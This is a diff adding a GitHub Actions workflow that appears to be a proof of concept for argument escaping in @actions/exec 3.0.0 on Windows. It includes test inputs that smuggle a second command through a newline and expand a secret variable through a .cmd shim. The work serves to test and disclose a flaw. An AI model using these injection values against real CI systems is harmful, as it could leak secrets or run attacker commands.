@@ -1,0 +1,53 @@
+name: poc-exec-cmd-escape
+on:
+  workflow_dispatch:
+jobs:
+  win:
+    runs-on: windows-latest
+    env:
+      MY_SECRET: S3cr3t-T0ken-12345
+    steps:
+      - name: install @actions/exec 3.0.0
+        shell: pwsh
+        run: |
+          npm init -y | Out-Null
+          npm install "@actions/exec@3.0.0" --no-fund --no-audit | Out-Null
+          npm ls "@actions/exec"
+      - name: write evil.cmd and test.js
+        shell: pwsh
+        run: |
+          [IO.File]::WriteAllText("$PWD\evil.cmd", "@echo off`r`necho RECEIVED:%*>received.txt`r`nexit /b 0`r`n")
+          $js = @'
+          const exec = require('@actions/exec');
+          const { spawnSync } = require('child_process');
+          const fs = require('fs'), path = require('path');
+          const shim = path.resolve('evil.cmd');
+          const SECRET = 'S3cr3t-T0ken-12345';
+          function check(tag){
+            const got = fs.existsSync('received.txt') ? fs.readFileSync('received.txt','utf8') : '(no received.txt)';
+            console.log('[' + tag + '] received.txt: ' + got.trim().split(SECRET).join('<SECRET-VALUE>'));
+            console.log('[' + tag + '] expansion: ' + (got.includes(SECRET) ? 'CONFIRMED' : 'no'));
+            fs.rmSync('received.txt', { force: true });
+          }
+          (async () => {
+            try { await exec.exec(shim, ['%MY_SECRET%']); } catch (e) { console.log('T1 threw:', e.message); }
+            check('T1 exec(%MY_SECRET%)');
+            try { await exec.exec(shim, ['safe\n echo PWNED> pwned.txt']); } catch (e) { console.log('T2 threw:', e.message); }
+            console.log('[T2 exec(newline)] pwned.txt: ' + (fs.existsSync('pwned.txt') ? 'CONFIRMED-INJECTION' : 'blocked'));
+            const r3 = spawnSync(shim, ['%MY_SECRET%']);
+            console.log('[T3 spawn default] error: ' + (r3.error ? r3.error.message : 'none'));
+            check('T3 spawn default');
+            const r4 = spawnSync(shim, ['%MY_SECRET%'], { windowsVerbatimArguments: true });
+            console.log('[T4 spawn verbatim] error: ' + (r4.error ? r4.error.message : 'none'));
+            check('T4 spawn verbatim');
+          })();
+          '@
+          [IO.File]::WriteAllText("$PWD\test.js", $js)
+      - name: run tests
+        shell: pwsh
+        run: node test.js
+      - name: final verdict
+        if: always()
+        shell: pwsh
+        run: |
+          if (Test-Path pwned.txt) { "FINAL: command injection CONFIRMED (pwned.txt exists)" } else { "FINAL: injection blocked" }
